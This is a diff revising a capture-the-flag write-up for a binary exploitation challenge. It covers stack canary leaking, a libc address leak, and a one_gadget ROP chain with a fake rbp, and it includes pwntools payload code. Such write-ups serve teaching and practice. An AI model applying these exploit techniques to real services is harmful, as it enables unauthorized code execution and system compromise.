@@ -42,11 +42,11 @@ void plin(void)
 }
 ```
 
-This function runs in a loop and keeps reading and echoing user input into a local buffer. Each iteration reads 0x80 (128) bytes into a buffer that is only 88 bytes long, unless the string "plin plin plon" is detected in the input.
+This function runs in a loop and keeps reading and echoing user input into a local buffer. Each iteration reads 0x80 (128) bytes into a buffer that is only 88 bytes long. The loop stops when the user inputs the string "plin plin plon".
 
 Leaking the canary is quite straightforward. Since the program echoes our input back, we can overflow the buffer just enough to overwrite the first byte of the canary.  
 
-The stack canary always starts with a null byte {{<inlineCode>}}\x00{{</inlineCode>}}. By sending 89 bytes, we overwrite that first null byte with a non‑zero value. When the program prints our input, it continues past the original buffer boundary and leaks the remaining 7 bytes of the canary.
+The stack canary always starts with a null byte {{<inlineCode>}}\x00{{</inlineCode>}}. By sending 89 bytes, we overwrite that first null byte with a non‑zero value so that when the program prints our input, it continues past the original buffer boundary and leaks the remaining 7 bytes of the canary.
 
 ```python
 io.send(b"A" * 89)
@@ -60,22 +60,21 @@ log.success(f"canario: {hex(canary)}")
 
 The next step is to leak a libc address in order to calculate the libc base. Since the *plin()* function runs in a loop, we can perform a second overflow to leak pointers remaining on the stack from previous function calls.
 
-By inspecting the stack in {{<inlineCode>}}PWNDBG{{</inlineCode>}}, we can see a return chain that eventually reaches libc. In particular, there is a saved return address pointing into *__libc_start_main+128*. This pointer is not directly reachable with a single 128‑byte overflow, since it is located further down the stack (inside the caller’s frame). However, before reaching that return address in memory, there is a saved base pointer at a fixed offset from the libc address that we can leak instead.
+By inspecting the stack with {{<inlineCode>}}PWNDBG{{</inlineCode>}}, we can identify a frame that eventually reaches libc. In particular, there is a saved return address pointing to {{<inlineCode>}}__libc_start_main+128{{</inlineCode>}}. This address is not directly reachable with a single 128‑byte overflow, since it lies deeper in the caller’s stack frame. However, just before this return address, there is a saved base pointer at a fixed offset from the libc address that we can leak.
 
-<p>
-  <img src="/assets/img/challengesImgs/Plin_plin_plon/2026-02-24_18h19_08.png" 
-  alt="Descripción"/>
-</p>
+Leaking {{<inlineCode>}}0x7ffff7c29d90{{</inlineCode>}}, which is at a constant offset from {{<inlineCode>}}__libc_start_main+128{{</inlineCode>}}, allows us to calculate the libc base reliably.
 
-Since this saved RBP probably belongs to another libc function that PWNDBG didnt find and keeps a constant offset relative to `__libc_start_main`, leaking it is enough to calculate the libc base.
+<p> <img src="/assets/img/challengesImgs/Plin_plin_plon/2026-02-24_18h19_08.png" alt="Stack layout showing the saved RBP and return address" style="display: block; margin: auto;"/> </p>
+
+Since this saved RBP likely belongs to another libc function not explicitly identified by {{<inlineCode>}}PWNDBG{{</inlineCode>}}, its constant offset relative to {{<inlineCode>}}__libc_start_main{{</inlineCode>}} is sufficient for calculating the libc base.
 
 ```python 
 io.send(b"B"*(88+8*4))
 io.recvuntil(b"B"*(88+8*4))
-libc_leak = io.recv(6)
-libc_leak = u64(libc_leak.ljust(8, b"\x00"))
-log.success(f"random: {hex(libc_leak)}")
-libc_leak = libc_leak + 176 
+none_leak = io.recv(6)
+none_leak = u64(none_leak.ljust(8, b"\x00"))
+log.success(f"None: {hex(none_leak)}")
+libc_leak = none_leak + 176 
 log.success(f"Libc: {hex(libc_leak)}")
 libc.address = libc_leak - libc.sym['__libc_start_main'] - 0x80
 log.success(f"Libc base: {hex(libc.address)}")
@@ -90,7 +89,7 @@ My first idea was to use a {{<inlineCode>}}one_gadget{{</inlineCode>}}. However,
 
 <p>
   <img src="/assets/img/challengesImgs/Plin_plin_plon/2026-02-24_18h31_55.png" 
-  alt="Descripción"/>
+  alt="Descripción" style="display: block; margin: auto;"/>
 </p>
 
 Since we only have 40 bytes available for the ROP chain, building a full manual **ret2libc** chain (setting up {{<inlineCode>}}rdi{{</inlineCode>}}, {{<inlineCode>}}rsi{{</inlineCode>}}, {{<inlineCode>}}rdx{{</inlineCode>}}, etc.) was not possible, as there simply wasn't enough space to fit all the required gadgets while keeping the stack properly aligned.
@@ -107,12 +106,12 @@ constraints:
   [rdx] == NULL || rdx == NULL || rdx is a valid envp
 ```
 
-Really not that difficult contstraints, but because I haven't done this before, it wasnt my first approach. This simple code make the work for setting up RSI, as RDX was already NULL by default:
+Really not that difficult contstraints, but because I haven't done this before, it wasnt my first approach. This simple code make the work for setting up {{<inlineCode>}}rsi{{</inlineCode>}}, as {{<inlineCode>}}rdx{{</inlineCode>}} was already **NULL** in the stack:
 
 ```python
 rop = ROP(libc)
 one_gadget_offset = 0xebc88 
-gadget_final = libc.address + one_gadget_offset
+final_gadget = libc.address + one_gadget_offset
 POP_RSI = rop.find_gadget(['pop rsi', 'ret'])[0]
 
 payload  = b"plin plin plon\x00"
@@ -120,23 +119,23 @@ payload += b"A" * (88 - len(payload))
 payload += p64(canary)
 payload += p64(POP_RSI)
 payload += p64(0)
-payload += p64(gadget_final)
+payload += p64(final_gadget)
 ```
 
 # Handling the "leave; ret"
 
 When we send the payload, we overwrite the return address of the *plin()* function with the address of our {{<inlineCode>}}one_gadget{{</inlineCode>}}. However, there is a problem: the last instructions of *plin()* are {{<inlineCode>}}leave ; ret{{</inlineCode>}}, meaning that before returning to our {{<inlineCode>}}one_gadget{{</inlineCode>}}, the function executes {{<inlineCode>}}leave{{</inlineCode>}}. This instruction does two things: it sets {{<inlineCode>}}rsp{{</inlineCode>}} to the value of {{<inlineCode>}}rbp{{</inlineCode>}} and then pops the top of the stack into {{<inlineCode>}}rbp{{</inlineCode>}}.
 
-If we overwrite the saved RBP with an invalid value (for example {{<inlineCode>}}0x00{{</inlineCode>}}), the program crashes while executing {{<inlineCode>}}leave{{</inlineCode>}} before reaching the {{<inlineCode>}}one_gadget{{</inlineCode>}}. If {{<inlineCode>}}rbp{{</inlineCode>}} does not contain a valid mapped address, execution stops immediately.
+If we overwrite the saved {{<inlineCode>}}rbp{{</inlineCode>}} with an invalid value (for example {{<inlineCode>}}0x00{{</inlineCode>}}), the program crashes while executing {{<inlineCode>}}leave{{</inlineCode>}} before reaching the {{<inlineCode>}}one_gadget{{</inlineCode>}}. If {{<inlineCode>}}rbp{{</inlineCode>}} does not contain a valid mapped address, execution stops immediately.
 
-To prevent this, we need to provide a valid value as the saved {{<inlineCode>}}rbp{{</inlineCode>}}. It doesn’t need to point to anything specific for our ROP chain, just to a valid mapped address so that the {{<inlineCode>}}leave{{</inlineCode>}} instruction can complete safely.
+To prevent this, we need to provide a valid value as the saved {{<inlineCode>}}rbp{{</inlineCode>}}. It doesn’t need to point to anything specific for our **ROP chain**, just to a valid mapped address so that the {{<inlineCode>}}leave{{</inlineCode>}} instruction can complete safely.
 
 A convenient choice is {{<inlineCode>}}libc.sym['environ']{{</inlineCode>}}, which points to the environment variables stored on the stack. Since we already know the libc base, we can calculate its address and use it as a valid target. By placing it as a fake {{<inlineCode>}}rbp{{</inlineCode>}}, the {{<inlineCode>}}leave ; ret{{</inlineCode>}} sequence completes successfully and our {{<inlineCode>}}one_gadget{{</inlineCode>}} is executed, giving us a shell.
 
 ```python
 rop = ROP(libc)
 one_gadget_offset = 0xebc88 
-gadget_final = libc.address + one_gadget_offset
+final_gadget = libc.address + one_gadget_offset
 POP_RSI = rop.find_gadget(['pop rsi', 'ret'])[0]
 fake_rbp = libc.sym['environ']
 
@@ -146,9 +145,9 @@ payload += p64(canary)
 payload += p64(fake_rbp)
 payload += p64(POP_RSI)
 payload += p64(0)
-payload += p64(gadget_final)
+payload += p64(final_gadget)
 ```
 
 # Exploit
 
-Exploit can be found [here](https://github.com/F1gueron/writeups/blob/main/pwn/hackon2026/plin_plin_plonSolver.py)
+Full exploit can be found [here](https://github.com/F1gueron/writeups/blob/main/pwn/hackon2026/plin_plin_plonSolver.py)
